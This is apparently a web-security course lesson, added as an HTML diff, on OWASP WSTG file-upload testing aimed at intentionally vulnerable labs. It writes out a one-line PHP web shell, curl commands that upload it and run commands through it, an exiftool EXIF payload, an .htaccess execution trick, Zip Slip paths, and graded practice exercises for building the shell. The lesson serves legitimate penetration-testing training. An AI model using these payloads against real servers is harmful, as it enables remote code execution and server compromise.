@@ -1,0 +1,313 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>10.6 · WSTG-BUSL-08/09 · File upload: unexpected &amp; malicious files</title>
+<link rel="stylesheet" href="../../assets/course.css">
+</head>
+<body>
+<main>
+
+<nav class="topnav">
+  <a href="../../index.html">WSTG course</a>
+  <span>›</span><a href="index.html">Ch 10 · Business Logic</a>
+  <span>›</span><span>Lesson 10.6</span>
+  <span class="spacer"></span>
+  <a href="../../reference/interview-bank.html">Interview bank</a>
+  <a href="../../reference/wstg-map.html">WSTG map</a>
+</nav>
+
+<p class="kicker">Chapter 10 · Business Logic · Lesson 10.6 · WSTG-BUSL-08 + 09</p>
+<h1>File upload: unexpected &amp; malicious files</h1>
+<p class="subtitle">An upload form is a door into the file system. Test what it accepts, then what it will run.</p>
+<div class="meta">
+  <span><b>Time</b> ~50 min</span>
+  <span><b>You'll be able to</b> climb the file-upload bypass ladder, land a web shell for RCE, and spot archive-extraction and content-based upload attacks</span>
+  <span><b>Primary source</b> <a href="https://wstg.owasp.org/latest/14-Business_Logic/08-Upload_of_Unexpected_File_Types/">WSTG 14.8</a> + <a href="https://wstg.owasp.org/latest/14-Business_Logic/09-Upload_of_Malicious_Files/">14.9</a></span>
+</div>
+
+<div class="callout mission">
+  <span class="label">Why this, for you</span>
+  <p><strong>Client VAPTs:</strong> an upload that lets you drop an executable file in the web root is remote code execution — the single highest-severity finding you can write. Even without RCE, an upload that stores HTML/SVG served from the app's origin is stored XSS, and an archive extractor that follows <code>../</code> or symlinks is arbitrary file write or read.
+  <strong>Interviews:</strong> "Walk me through testing a file upload" is a classic. The answer is the bypass ladder (client JS → Content-Type → extension → magic bytes → content) and knowing that RCE needs the file <em>in the web root</em> and <em>executed</em>.
+  <strong>OSCP:</strong> a web-shell upload is one of the most common footholds on the exam — this lesson is core exam material, not just a VAPT nicety.</p>
+</div>
+
+<div class="panel no-print" style="border-left:3px solid var(--accent);">
+  <h4>First, 60 seconds of recall (10.1 &amp; 5.1)</h4>
+  <p class="muted" style="margin-top:0;">Say the answers out loud before reading on.</p>
+  <ol style="margin:0;">
+    <li>In 10.1 you learned a value is only safe once the server re-checks it. Is a file's <em>name</em> and <em>Content-Type</em> any more trustworthy?</li>
+    <li>From 5.1, how does a <code>../</code> sequence climb out of an intended directory — and why does that matter for a ZIP you upload?</li>
+    <li>For an uploaded web shell to give you RCE, what two conditions must both hold?</li>
+  </ol>
+  <details><summary>Check yourself</summary>
+    <p>1. No — the filename, extension and <code>Content-Type</code> are all client-controlled; the server must inspect the actual bytes. 2. <code>../</code> walks up the tree; a malicious archive can carry entries like <code>../../../shell.php</code> that extract outside the target folder (Zip Slip). 3. The file must land <em>inside the web root</em> and the server must be configured to <em>execute</em> that file type.</p>
+  </details>
+</div>
+
+<h2><span class="num">01</span>The key idea: accept only what you can handle, execute nothing you didn't mean to</h2>
+<p>Two tests, one surface. <strong>Upload of unexpected file types</strong> (14.8) asks whether the app accepts only the file types its functionality is designed for — a CSV importer should reject an HTML file, an avatar field should reject a PHP script. The risk is that an unexpected type is stored and later <em>executed</em> or served in a way that harms the app. <strong>Upload of malicious files</strong> (14.9) goes further: even an <em>accepted</em> type can carry a malicious payload — a JPEG with PHP in its metadata, an SVG with script, a ZIP that extracts a shell, a macro-laden Office doc — so the content, not just the type, must be checked. The throughline is that the filename, the extension and the <code>Content-Type</code> header are all client-controlled hints, never proof; the server must validate the <em>actual contents</em> with an allow-list, and must be configured so that uploaded files can never run as code or be served inline from its own origin.</p>
+
+<h2><span class="num">02</span>Methodology card</h2>
+<p class="muted" style="margin-top:-.3rem;">The standing structure. Walk it top to bottom on every target.</p>
+<div class="method">
+  <div class="mhead">Test file upload — how to test, in order</div>
+  <div class="mrow first"><div class="mnum">1</div><div class="mtext"><b>Test objective</b>Confirm the application accepts only the file types its functionality needs, validates the actual file contents rather than client-supplied hints, and stores and serves uploads so that they can never execute as code or render as active content from the app's origin.</div></div>
+  <div class="mrow"><div class="mnum">2</div><div class="mtext"><b>Where it lives / identifiers</b>Any upload: profile/avatar images, document importers (CSV, XLSX), complaint or support attachments, resume parsers, and bulk/ZIP uploads. First fingerprint the stack — the dangerous extension depends on it (<code>.php</code>/<code>.phtml</code> on PHP, <code>.jsp</code>/<code>.jspx</code> on Java, <code>.aspx</code>/<code>.ashx</code> on ASP.NET) — and find where the file is stored and under what URL it's served.</div></div>
+  <div class="mrow"><div class="mnum">3</div><div class="mtext"><b>First test case</b>Upload a harmless file of a <em>disallowed</em> type (for example an HTML or <code>.php</code> file) and watch where the check is: client-side JavaScript only, the request <code>Content-Type</code>, or the extension. If it's accepted, request the stored file's URL to see whether it executes or renders.</div></div>
+  <div class="mrow"><div class="mnum">4</div><div class="mtext"><b>If no signal → escalate</b>Climb the bypass ladder: forge <code>Content-Type: image/jpeg</code> on a script; use alternate executable extensions (<code>.phtml</code>, <code>.php5</code>, <code>.phar</code>) and double extensions (<code>shell.jpg.php</code>); change case (<code>.PhP</code>); add trailing dots/spaces/null bytes on old stacks; add valid magic bytes or hide code in EXIF metadata; drop a config file (<code>.htaccess</code>, <code>web.config</code>, <code>.user.ini</code>) to make a permitted extension run; and for archives, test Zip Slip (<code>../</code> paths), symlink extraction, and decompression bombs. Combine techniques where one filter alone blocks you.</div></div>
+  <div class="mrow"><div class="mnum">5</div><div class="mtext"><b>Confirm it's real</b>For RCE, prove execution — your web shell runs a command (<code>id</code>, <code>whoami</code>, read a file). For stored XSS, open the uploaded SVG/HTML from the app's origin and show the script running. For an archive flaw, show the file written outside the target directory or a sensitive file read. Capture the upload request and the proof of execution for the report.</div></div>
+  <div class="mrow"><div class="mnum">6</div><div class="mtext"><b>False positives / red herrings</b>A file accepted but stored outside the web root or served with <code>Content-Disposition: attachment</code> and <code>X-Content-Type-Options: nosniff</code>, so it never executes or renders; a sandboxed/off-origin file store; client-side rejection that the server re-checks anyway; and a tampered HTTP <em>response</em> or request that changes the display but not the server's actual decision — tampering is a technique, not a finding on its own.</div></div>
+  <div class="mrow stop"><div class="mnum">7</div><div class="mtext"><b>When to stop → "not applicable"</b>You tried disallowed types through every filter layer, the whole extension/Content-Type/magic-byte/metadata/config/archive ladder, and the server validated actual content against an allow-list, stored uploads off the execution path, and served them as inert downloads from a safe origin. Then the upload is sound; record it and move on.</div></div>
+  <div class="mrow impact"><div class="mnum">8</div><div class="mtext"><b>Business impact</b>A malicious upload that executes is full server compromise — RCE, file-system access, the back-end database. Lesser outcomes still bite: stored XSS against other users and admins, arbitrary file read/write via archive flaws, and denial of service from a decompression bomb.</div></div>
+</div>
+
+<h2><span class="num">03</span>The bypass ladder</h2>
+<table>
+  <thead><tr><th>Filter the app uses</th><th>How you climb past it</th></tr></thead>
+  <tbody>
+    <tr><td><b>Client-side JavaScript</b> only</td><td>Intercept in a proxy and send the real file — the JS never ran on the wire.</td></tr>
+    <tr><td><b>Content-Type header</b> check</td><td>Set <code>Content-Type: image/jpeg</code> on your <code>.php</code>; the header is attacker-controlled.</td></tr>
+    <tr><td><b>Extension allow/deny list</b></td><td>Alternate extensions (<code>.phtml</code>, <code>.php5</code>, <code>.phar</code>, <code>.pht</code>), double extensions (<code>shell.jpg.php</code>), case (<code>.PhP</code>), trailing <code>. </code> / <code>;</code> / null byte on old stacks.</td></tr>
+    <tr><td><b>Magic-byte / content sniff</b></td><td>Prepend valid image magic bytes, or hide code in metadata (<code>exiftool -Comment='&lt;?php ... ?&gt;'</code>) so it parses as a real image.</td></tr>
+    <tr><td><b>Only a permitted extension runs</b></td><td>Upload a config file: <code>.htaccess</code> (<code>AddType application/x-httpd-php .png</code>), <code>web.config</code> on IIS, or <code>.user.ini</code> (<code>auto_prepend_file</code>) to make a benign extension execute.</td></tr>
+    <tr><td><b>Archive extraction</b></td><td>Zip Slip (<code>../../../shell.php</code> paths), symlinks pointing at <code>/etc/passwd</code>, or a decompression bomb for DoS.</td></tr>
+  </tbody>
+</table>
+<p class="muted">Even accepted types carry risk: <strong>SVG</strong> is XML and can hold script (stored XSS when served inline as <code>image/svg+xml</code> from your origin, or XXE if parsed); <strong>polyglots</strong> are valid as both an image and JavaScript; <strong>CSV</strong> enables formula injection; <strong>Office</strong> files carry macros; <strong>PDFs</strong> carry JavaScript. And a newer twist: if the app extracts text from an uploaded PDF/DOCX and feeds it to an <em>AI</em> component, embedded instructions become indirect prompt injection — a structurally benign file that still steers the app.</p>
+
+<div class="diagram panel" style="border:1px solid var(--rule);border-radius:8px;padding:.9rem;">
+<svg viewBox="0 0 640 300" xmlns="http://www.w3.org/2000/svg" font-family="var(--sans)" font-size="12.5" role="img" aria-label="Each upload filter layer has a bypass; RCE needs the file in the web root and executed">
+  <text x="320" y="20" text-anchor="middle" font-weight="700" fill="var(--accent)">Four filter layers, four bypasses — then two conditions for RCE</text>
+
+  <g font-size="10.5">
+    <rect x="30" y="42" width="150" height="34" rx="5" fill="none" stroke="var(--rule)"/>
+    <text x="105" y="63" text-anchor="middle" font-weight="700">1 · Client JS</text>
+    <rect x="30" y="86" width="150" height="34" rx="5" fill="none" stroke="var(--rule)"/>
+    <text x="105" y="107" text-anchor="middle" font-weight="700">2 · Content-Type</text>
+    <rect x="30" y="130" width="150" height="34" rx="5" fill="none" stroke="var(--rule)"/>
+    <text x="105" y="151" text-anchor="middle" font-weight="700">3 · Extension</text>
+    <rect x="30" y="174" width="150" height="34" rx="5" fill="none" stroke="var(--rule)"/>
+    <text x="105" y="195" text-anchor="middle" font-weight="700">4 · Magic bytes</text>
+  </g>
+  <g font-size="10" fill="var(--accent)">
+    <text x="196" y="63">→ proxy past it</text>
+    <text x="196" y="107">→ forge image/jpeg</text>
+    <text x="196" y="151">→ .phtml / shell.jpg.php</text>
+    <text x="196" y="195">→ EXIF payload / polyglot</text>
+  </g>
+
+  <g>
+    <rect x="400" y="60" width="210" height="60" rx="6" fill="var(--accent)" opacity="0.12" stroke="var(--accent)"/>
+    <text x="505" y="80" text-anchor="middle" font-weight="700">Condition A</text>
+    <text x="505" y="100" text-anchor="middle" fill="var(--muted)" font-size="11">file lands IN the web root</text>
+  </g>
+  <g>
+    <rect x="400" y="132" width="210" height="60" rx="6" fill="var(--accent)" opacity="0.12" stroke="var(--accent)"/>
+    <text x="505" y="152" text-anchor="middle" font-weight="700">Condition B</text>
+    <text x="505" y="172" text-anchor="middle" fill="var(--muted)" font-size="11">server runs that type as code</text>
+  </g>
+  <text x="505" y="214" text-anchor="middle" fill="var(--bad)" font-weight="700" font-size="12">A + B = web shell → RCE</text>
+
+  <rect x="30" y="230" width="580" height="44" rx="6" fill="var(--rule)" opacity="0.18" stroke="var(--rule)"/>
+  <text x="320" y="250" text-anchor="middle" font-weight="700">Climbing the ladder gets the file accepted; RCE still needs BOTH conditions</text>
+  <text x="320" y="268" text-anchor="middle" fill="var(--muted)" font-size="11">accepted-but-inert (off web root, served as a download) is a weaker finding, not RCE</text>
+</svg>
+</div>
+
+<h2><span class="num">04</span>Hands-on — bypass the type filter, then land a web shell</h2>
+<div class="callout ask"><span class="label">Where to run this (Windows + WSL)</span><p>Two environments. For the <em>unexpected type</em> half (14.8), Juice Shop in <code>wsl</code> (<code>docker run --rm -p 3000:3000 bkimminich/juice-shop</code>) has a Complaint upload that accepts only PDF/ZIP — the <em>Upload Type</em> challenge. For the <em>malicious file / RCE</em> half (14.9), use PortSwigger's <em>Remote code execution via web shell upload</em> lab (free Academy account), because a local lab won't actually execute your shell. Drive both in <strong>Burp</strong> to edit the multipart request; <code>curl</code> with <code>-F</code> does file uploads from WSL too.</p></div>
+
+<ol class="steps">
+  <li><b>Find where the type check lives (beat 3)</b>
+<pre><code><span class="c"># upload a disallowed type and watch the request; Juice Shop complaint expects PDF/ZIP</span>
+curl -s -i -F "file=@evil.html;type=application/pdf" http://localhost:3000/file-upload</code></pre>
+<p class="explain">Sending an HTML file while claiming <code>type=application/pdf</code> tests whether the server trusts the <code>Content-Type</code> you send. If it's accepted, the check is client-side or header-based, not content-based — the 14.8 failure. Confirm the exact endpoint from Burp's proxy history first.</p></li>
+
+  <li><b>Climb the extension ladder</b>
+<pre><code><span class="c"># alternate/double extensions the server may still run as code</span>
+curl -s -i -F "file=@shell.phtml;type=image/jpeg" https://LAB-ID.web-security-academy.net/my-account/avatar \
+  -b "session=&lt;cookie&gt;"</code></pre>
+<p class="explain">On the web-shell lab, try the ladder: <code>.phtml</code>, <code>.php5</code>, double extension <code>shell.jpg.php</code>, forged <code>Content-Type: image/jpeg</code>. Each defeats one filter layer; combine them when a single trick is blocked.</p></li>
+
+  <li><b>Build and upload a web shell (14.9)</b>
+<pre><code><span class="c"># a one-line PHP shell: run any command passed in ?cmd=</span>
+echo '&lt;?php system($_GET["cmd"]); ?&gt;' &gt; shell.php
+curl -s -i -F "file=@shell.php" https://LAB-ID.web-security-academy.net/my-account/avatar \
+  -b "session=&lt;cookie&gt;"</code></pre>
+<p class="explain">The shell executes whatever you pass in the <code>cmd</code> parameter. For the upload to pay off it must land <em>in the web root</em> and the server must <em>run</em> <code>.php</code> — the two conditions from the diagram. Note the stored path from the response.</p></li>
+
+  <li><b>Confirm execution — prove RCE (beat 5)</b>
+<pre><code><span class="c"># request the stored shell and run a command to prove code execution</span>
+curl -s "https://LAB-ID.web-security-academy.net/files/avatars/shell.php?cmd=id"</code></pre>
+<p class="explain">If the response returns the output of <code>id</code> (or on the lab, the contents of a secret file), you have remote code execution — the finding. A file that was accepted but never executes is a weaker issue, not RCE. Capture the upload request and this command output.</p></li>
+
+  <li><b>Test content-based attacks on accepted types</b>
+<pre><code><span class="c"># hide PHP in a real JPEG's metadata, or upload an SVG with script</span>
+exiftool -Comment='&lt;?php system($_GET["cmd"]); ?&gt;' cat.jpg</code></pre>
+<p class="explain">Even an accepted image can be malicious: an EXIF-embedded payload runs if the file is later included as code, and an SVG served inline as <code>image/svg+xml</code> from the app's origin gives stored XSS. For archives, test a Zip Slip entry (<code>../../../shell.php</code>) or a symlink to <code>/etc/passwd</code>.</p></li>
+
+  <li><b>Apply the stop rule</b>
+<p class="explain" style="font-family:var(--sans);">If the server had validated actual content against an allow-list, stored uploads off the execution path, and served them as inert downloads (<code>Content-Disposition: attachment</code>, <code>nosniff</code>, isolated origin), you'd write "upload sound." Where a shell executed, document the upload request, the stored URL, and the command output proving RCE — your highest-severity finding.</p></li>
+</ol>
+
+<h2><span class="num">05</span>Practice — write the command</h2>
+<div class="exercise panel" data-exercise>
+  <div class="task" data-model='curl -s -i -F "file=@evil.html;type=application/pdf" http://localhost:3000/file-upload'>
+    <p class="task-text"><b>1.</b> Upload an HTML file while claiming a PDF <code>Content-Type</code>, to test whether the server trusts the header.</p>
+    <script type="application/json" class="checks">
+      [ {"re":"curl|Invoke-WebRequest", "ok":"Makes the request", "miss":"Use curl"},
+        {"re":"-F |--form|multipart", "ok":"Sends a multipart upload", "miss":"Upload a file with -F"},
+        {"re":"type=|Content-Type", "ok":"Spoofs the Content-Type", "miss":"Claim a permitted type with ;type="} ]
+    </script>
+    <p class="model-note">The filename and Content-Type are hints, not proof — the server must inspect the bytes.</p>
+  </div>
+  <div class="task" data-model='echo "<?php system($_GET[cmd]); ?>" > shell.php'>
+    <p class="task-text"><b>2.</b> Create a one-line PHP web shell that runs any command passed in a <code>cmd</code> parameter.</p>
+    <script type="application/json" class="checks">
+      [ {"re":"php|system|shell_exec|passthru", "ok":"Uses a PHP command runner", "miss":"Use a PHP shell (system/shell_exec)"},
+        {"re":"cmd|_GET|_REQUEST", "ok":"Reads the command from a parameter", "miss":"Read the command from a GET parameter"},
+        {"re":"\\.php|>\\s*\\w+\\.php", "ok":"Saves it as a .php file", "miss":"Write it to a .php file"} ]
+    </script>
+    <p class="model-note">Keep a copy IP-restricted or random-named on real targets, and remove it when done.</p>
+  </div>
+  <div class="task" data-model='curl -s "https://LAB-ID.web-security-academy.net/files/avatars/shell.php?cmd=id"'>
+    <p class="task-text"><b>3.</b> Request the uploaded shell and run <code>id</code> to prove remote code execution.</p>
+    <script type="application/json" class="checks">
+      [ {"re":"curl|Invoke-WebRequest", "ok":"Makes the request", "miss":"Use curl"},
+        {"re":"shell\\.php|\\.php", "ok":"Targets the uploaded shell", "miss":"Request the uploaded .php shell"},
+        {"re":"cmd=", "ok":"Passes a command", "miss":"Pass a command via ?cmd="} ]
+    </script>
+    <p class="model-note">Command output in the response is the proof of RCE — a stored-but-inert file is not.</p>
+  </div>
+</div>
+
+<h2><span class="num">06</span>Recall check</h2>
+<div class="quiz panel" data-quiz>
+  <div class="q" data-answer="3">
+    <p class="q-text">1. Why is the <code>Content-Type</code> header never proof of a file's real type?</p>
+    <ol class="q-options">
+      <li>Because browsers randomise it on every upload</li>
+      <li>Because it is encrypted and the server can't read it</li>
+      <li>Because it is client-controlled and can be set to anything</li>
+      <li>Because it only applies to GET requests, not uploads</li>
+    </ol>
+    <div class="q-explain">The filename, extension and Content-Type are all attacker-supplied hints. The server must inspect the actual bytes and validate against an allow-list.</div>
+  </div>
+  <div class="q" data-answer="1">
+    <p class="q-text">2. For an uploaded web shell to give RCE, which two conditions must both hold?</p>
+    <ol class="q-options">
+      <li>The file lands in the web root and the server runs that type as code</li>
+      <li>The file is over 1&nbsp;MB and the server has anti-virus disabled</li>
+      <li>The upload uses HTTPS and the user is authenticated as admin</li>
+      <li>The filename is random and the server caches the response</li>
+    </ol>
+    <div class="q-explain">Both are required: a shell stored outside the web root, or a type the server won't execute, gives you an accepted file but no code execution.</div>
+  </div>
+  <div class="q" data-answer="4">
+    <p class="q-text">3. The server blocks <code>.php</code> but you suspect it still executes some PHP extensions. What do you try?</p>
+    <ol class="q-options">
+      <li>Rename the file to <code>shell.txt</code> and hope it runs</li>
+      <li>Upload the same file one hundred times quickly</li>
+      <li>Change the request to HTTP/2</li>
+      <li>Alternate extensions like <code>.phtml</code>, <code>.php5</code> or a double extension <code>shell.jpg.php</code></li>
+    </ol>
+    <div class="q-explain">Many servers still run alternate PHP extensions or only check that <code>.jpg</code> appears in the name. The ladder includes <code>.phtml</code>, <code>.php5</code>, <code>.phar</code>, case changes and double extensions.</div>
+  </div>
+  <div class="q" data-answer="2">
+    <p class="q-text">4. How can an attacker make the server execute an uploaded <code>.png</code> as PHP?</p>
+    <ol class="q-options">
+      <li>By setting the PNG's width to zero pixels</li>
+      <li>By uploading an <code>.htaccess</code> with <code>AddType application/x-httpd-php .png</code></li>
+      <li>By renaming the PNG to uppercase <code>.PNG</code></li>
+      <li>By compressing the PNG with maximum deflate</li>
+    </ol>
+    <div class="q-explain">A dropped <code>.htaccess</code> (Apache), <code>web.config</code> (IIS) or <code>.user.ini</code> (PHP-FPM) can reconfigure how the directory handles files, making a benign extension run as code.</div>
+  </div>
+  <div class="q" data-answer="1">
+    <p class="q-text">5. An accepted <code>.svg</code> upload is served inline from the app's origin. What's the risk?</p>
+    <ol class="q-options">
+      <li>Stored XSS, because SVG is XML and can contain script</li>
+      <li>Nothing — SVGs are always rendered as static images</li>
+      <li>A buffer overflow in the image decoder</li>
+      <li>The SVG will overwrite other users' avatars</li>
+    </ol>
+    <div class="q-explain">An SVG opened directly or embedded as a document executes its script; served inline as <code>image/svg+xml</code> from your origin, that's stored XSS (and it can enable XXE if parsed).</div>
+  </div>
+  <div class="q" data-answer="4">
+    <p class="q-text">6. <span class="muted">(from 5.1)</span> How does a malicious ZIP abuse an extractor that doesn't validate paths?</p>
+    <ol class="q-options">
+      <li>By compressing itself infinitely to crash the parser</li>
+      <li>By renaming entries to uppercase to evade the filter</li>
+      <li>By encrypting the archive so the server can't scan it</li>
+      <li>By carrying entries like <code>../../../shell.php</code> that extract outside the target folder</li>
+    </ol>
+    <div class="q-explain">Zip Slip reuses directory traversal: archive entries with <code>../</code> paths escape the intended directory on extraction, writing files anywhere the process can reach.</div>
+  </div>
+  <div class="q" data-answer="2">
+    <p class="q-text">7. <span class="muted">(from 10.1)</span> You tampered the HTTP response to show "upload valid". Is that the finding?</p>
+    <ol class="q-options">
+      <li>Yes — a valid-looking response always means acceptance</li>
+      <li>No — response/request tampering is a technique; only a back-end acceptance counts</li>
+      <li>Yes — but only if the file is larger than the limit</li>
+      <li>No — tampering a response is itself a separate vulnerability</li>
+    </ol>
+    <div class="q-explain">As with data validation, changing what the client sees proves nothing. The finding is the server actually accepting or executing the file — confirmed against its real behaviour, not a doctored display.</div>
+  </div>
+</div>
+
+<h2><span class="num">07</span>Interview drill — the five angles</h2>
+<p class="muted" style="margin-top:-.3rem;">Say each answer out loud. The green line is what you deliver in the room.</p>
+
+<div class="ivq"><span class="ivt">A · Concept</span>
+  <p class="ivqq">What's the difference between "unexpected file types" and "malicious files"?</p>
+  <p class="ivsay">"Unexpected types is about the app accepting a type its functionality was never meant to handle — an HTML or PHP file where it expected a CSV or image — which can then execute or render harmfully. Malicious files goes further: even an accepted type can carry a payload, like PHP in a JPEG's metadata, script in an SVG, a shell inside a ZIP, or a macro in an Office doc. The shared root cause is trusting the filename, extension or Content-Type instead of validating the actual contents."</p>
+</div>
+<div class="ivq"><span class="ivt">B · Methodology</span>
+  <p class="ivqq">Walk me through testing a file-upload feature.</p>
+  <p class="ivsay">"I fingerprint the stack so I know the dangerous extension, and find where uploads are stored and served. I upload a disallowed type to locate the check — client JS, Content-Type, or extension. Then I climb the ladder: forge the Content-Type, try alternate and double extensions, change case, add magic bytes or an EXIF payload, drop an <code>.htaccess</code> or <code>web.config</code>, and test archive extraction for Zip Slip and symlinks. I confirm RCE by making a web shell run a command, and I stop only when the server validates real content and serves uploads as inert files off the execution path."</p>
+</div>
+<div class="ivq"><span class="ivt disc">C · Discriminator</span>
+  <p class="ivqq">You uploaded a <code>.php</code> file and it was accepted. Is that RCE?</p>
+  <p class="ivsay">"Not yet — acceptance isn't execution. RCE needs two things: the file in the web root and the server configured to run that type. So I request the stored file and pass a command; if it returns the output of <code>id</code>, it's RCE. If the file is stored outside the web root, served as a download with <code>nosniff</code>, or from an isolated origin, it never executes — that's a weaker finding, maybe stored content at worst, not code execution. I always prove execution before calling it RCE."</p>
+</div>
+<div class="ivq"><span class="ivt">D · Remediation</span>
+  <p class="ivqq">How should a file upload be built securely?</p>
+  <p class="ivsay">"Validate the actual contents against a server-side allow-list of needed types, not the extension or Content-Type. Store uploads outside the web root or on an isolated origin with no application credentials, give them server-generated names, and serve them with <code>Content-Disposition: attachment</code> and <code>X-Content-Type-Options: nosniff</code> so they download rather than execute or render. Scan with anti-malware, re-validate content when files are moved or associated with records, and for archives validate every extracted path and reject symlinks and bombs. The theme is: never let an upload run as code or render as active content from your origin."</p>
+</div>
+<div class="ivq"><span class="ivt">E · Scenario</span>
+  <p class="ivqq">An avatar upload on a PHP app only checks the extension. What do you do?</p>
+  <p class="ivsay">"I confirm the stack is PHP and the avatars are served from the web root, then climb the ladder — forged Content-Type, <code>.phtml</code>/<code>.php5</code>, a double extension, or an EXIF payload in a valid JPEG. Once a shell lands, I request it with a command and confirm execution with <code>id</code>. That's critical-severity RCE, so I capture the upload request, the stored URL and the command output, keep the shell random-named and remove it afterwards, and recommend content-based allow-list validation plus serving avatars as inert downloads from an isolated origin."</p>
+</div>
+
+<p class="muted">These are saved in the growing <a href="../../reference/interview-bank.html#logic">interview bank</a> too.</p>
+
+<div class="callout ask">
+  <span class="label">Ask your teacher</span>
+  <p>Solve the web-shell lab and paste your upload request plus the response to <code>?cmd=id</code> — we'll write it up as a critical RCE in the TCS template, and I'll show you how to phrase the "accepted but inert" cases so you don't overclaim severity.</p>
+</div>
+
+<div class="callout">
+  <span class="label">Primary source: read this next</span>
+  <p><a href="https://wstg.owasp.org/latest/14-Business_Logic/08-Upload_of_Unexpected_File_Types/">WSTG 14.8 — Upload of Unexpected File Types</a> and <a href="https://wstg.owasp.org/latest/14-Business_Logic/09-Upload_of_Malicious_Files/">14.9 — Upload of Malicious Files</a>. ~15 minutes. The 14.9 sections on Zip Slip, symlink extraction, decompression bombs and content-specific risks (SVG, polyglots, CSV, Office, PDF) are the ones that separate a shell-upload checkbox from thorough upload testing.</p>
+</div>
+
+<div class="callout">
+  <span class="label">Practice labs</span>
+  <p class="practice" style="margin:.25rem 0;"><span class="plabel">PortSwigger</span> <a href="https://portswigger.net/web-security/file-upload/lab-file-upload-remote-code-execution-via-web-shell-upload">Remote code execution via web shell upload</a> <span class="lvl lvl-A">Apprentice</span> &nbsp;·&nbsp; <a href="https://portswigger.net/web-security/file-upload/lab-file-upload-web-shell-upload-via-content-type-restriction-bypass">Web shell upload via Content-Type restriction bypass</a> <span class="lvl lvl-A">Apprentice</span></p>
+  <p class="practice thm" style="margin:.25rem 0;"><span class="plabel">TryHackMe</span> <a href="https://tryhackme.com/room/uploadvulns">Upload Vulnerabilities</a> <span class="tier tier-P">Premium</span> &nbsp;·&nbsp; <a href="https://tryhackme.com/room/vulnversity">Vulnversity</a> <span class="tier tier-F">Free</span></p>
+  <p class="muted" style="margin:.4rem 0 0;">TryHackMe rooms marked Free / Premium; a PortSwigger lab needs a free Academy account.</p>
+</div>
+
+<div class="next">
+  <a href="0005-defenses-against-misuse.html">← 10.5 · Defenses against misuse</a>
+  <a href="0007-payments-denial-of-inventory.html">Next: 10.7 · Payments &amp; denial of inventory →</a>
+</div>
+
+</main>
+<script src="../../assets/quiz.js"></script>
+<script src="../../assets/exercise.js"></script>
+</body>
+</html>
